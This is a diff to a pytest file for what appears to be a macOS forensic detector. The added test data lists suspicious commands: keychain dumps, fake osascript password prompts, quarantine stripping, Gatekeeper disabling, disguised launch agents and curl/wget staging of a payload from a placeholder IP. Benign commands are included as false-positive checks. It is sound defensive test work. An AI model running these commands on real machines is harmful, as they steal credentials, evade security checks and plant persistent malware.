@@ -362,11 +362,18 @@ class TestWhatStartsByItself:
 
 class TestCommands:
     @pytest.mark.parametrize("command,sign", [("sudo log erase --all", "tracks"), ("sudo spctl --master-disable", "watchers off"), ("csrutil disable", "watchers off"), ("security dump-keychain -d login.keychain", "credentials"), ("security find-generic-password -wa Chrome", "credentials"),
-                                              ("cp a.plist ~/Library/LaunchAgents/", "keeps access"), ("sudo dscl . -append /Groups/admin GroupMembership bo", "keeps access"), ("sysadminctl -addUser bo -admin", "keeps access"), ("dseditgroup -o edit -a bo -t user admin", "keeps access"), ("/Users/Shared/upd", "odd place"), ("/private/tmp/x", "odd place")])
+                                              ("cp a.plist ~/Library/LaunchAgents/", "keeps access"), ("sudo dscl . -append /Groups/admin GroupMembership bo", "keeps access"), ("sysadminctl -addUser bo -admin", "keeps access"), ("dseditgroup -o edit -a bo -t user admin", "keeps access"), ("/Users/Shared/upd", "odd place"), ("/private/tmp/x", "odd place"),
+                                              ("launchctl load -w ~/Library/LaunchAgents/com.apple.updates.plist", "start entry"), ("sudo launchctl bootstrap system /Library/LaunchDaemons/com.apple.upd.plist", "start entry"), ("launchctl load /Users/Shared/x.plist", "start entry"),
+                                              ("xattr -c /tmp/update", "check avoided"), ("sudo xattr -r -d com.apple.quarantine /Users/Shared/upd", "check avoided"), ("xattr -cr '/private/tmp/App.app'", "check avoided"), ("spctl --add /tmp/x", "check avoided"), ("sudo spctl --global-disable", "watchers off"),
+                                              ("osascript -e 'display dialog \"macOS wants to make changes\" default answer \"\" with hidden answer'", "asks for a password"), ("osascript -e 'display dialog \"Your password:\" default answer \"\"'", "asks for a password"), ("dscl . -authonly ann hunter2", "asks for a password"),
+                                              ("chmod +x /Users/Shared/upd", "prepares a program"), ("chmod 755 /Users/Shared/upd", "prepares a program"), ("curl -so /Users/Shared/upd http://203.0.113.9/upd", "prepares a program"), ("curl http://203.0.113.9:8080/a > /tmp/a", "prepares a program"), ("wget -O /tmp/a 203.0.113.9/a", "prepares a program")])
     def test_what_stands_out_on_a_mac(self, command, sign):
         assert sign in dict(linux.signs(command))
 
-    @pytest.mark.parametrize("command", ["git log erase", "log show --last 1h", "spctl --status", "csrutil status", "security find-identity -v -p codesigning", "security find-generic-password -a x", "dscl . -read /Groups/admin", "ls ~/Library/LaunchAgents/", "brew install jq", "open /Users/Shared", "sudo systemsetup -getremotelogin", "launchctl list"])
+    @pytest.mark.parametrize("command", ["git log erase", "log show --last 1h", "spctl --status", "csrutil status", "security find-identity -v -p codesigning", "security find-generic-password -a x", "dscl . -read /Groups/admin", "ls ~/Library/LaunchAgents/", "brew install jq", "open /Users/Shared", "sudo systemsetup -getremotelogin", "launchctl list",
+                                         "launchctl load -w ~/Library/LaunchAgents/homebrew.mxcl.postgresql@16.plist", "launchctl bootstrap gui/501 /Users/ann/Library/LaunchAgents/homebrew.mxcl.redis.plist", "sudo launchctl load -w /System/Library/LaunchDaemons/com.apple.locate.plist", "launchctl kickstart -k gui/501/homebrew.mxcl.redis", "sudo launchctl load /Library/LaunchDaemons/com.example.app.plist",
+                                         "xattr -cr /Applications/MarkText.app", "xattr -d com.apple.quarantine ~/Downloads/tool", "xattr -l /tmp/x", "xattr -p com.apple.quarantine /tmp/x", "spctl --assess -v /Applications/X.app", "osascript -e 'display dialog \"The build is done\"'", "osascript -e 'display notification \"ok\"'",
+                                         "osascript -e 'display dialog \"Name of the branch:\" default answer \"main\"'", "chmod +x build.sh", "chmod +x /tmp/install.sh", "chmod 644 /Users/Shared/a.txt", "chmod 755 build.sh && ls /Users/Shared/", "curl -so /tmp/a.tgz https://example.org/a.tgz", "curl -o /tmp/a http://10.0.4.9/a", "curl -s 203.0.113.9", "curl -o a.tgz http://203.0.113.9/a.tgz", "dscl . -read /Users/ann"])
     def test_everyday_commands_are_quiet(self, command):
         assert linux.signs(command) == ()
 
@@ -394,6 +401,15 @@ class TestOverSsh:
             return {"file": str(out), "sha256": "A", "trouble": []}
         run({**got, "memory": "code", "exclude": ["mac-02"]}, tmp_path / "s", collect=collect, fence=Fence(["mac-02"], addresses=lambda n: ["10.0.0.7"] if n == "mac-01" else ["10.0.0.8"], names=lambda a: []), real=lambda t, p: "")
         assert seen == [("ann@mac-01", "macos", True, {})] and (tmp_path / "s" / "linux" / "mac-01.afa").exists()
+
+
+def test_the_trail_from_a_mac(tmp_path):
+    """An account whose program runs from an odd folder leads on, without a telling command. The same account with an ordinary program leads nowhere."""
+    people = ("live:accounts", "read", "", "account ann\nuid 501\nhome /Users/ann\nshell /bin/zsh\nadmins root ann")
+    typed = ("file:/Users/ann/.zsh_history", "read", "", b"ls\nssh build@db-7\n")
+    h = mac(tmp_path, *running(*ORDINARY, (400, 1, 501, "/Users/Shared/.x/upd", "/Users/Shared/.x/upd")), people, typed)
+    assert [(x["host"], x["user"]) for x in h["onward"]] == [("db-7", "ann")]
+    assert not mac(tmp_path, *running(*ORDINARY), people, typed)["onward"] and "stood_out" not in h["live"] and "uids" not in h
 
 
 def test_a_mac_in_a_case(tmp_path):
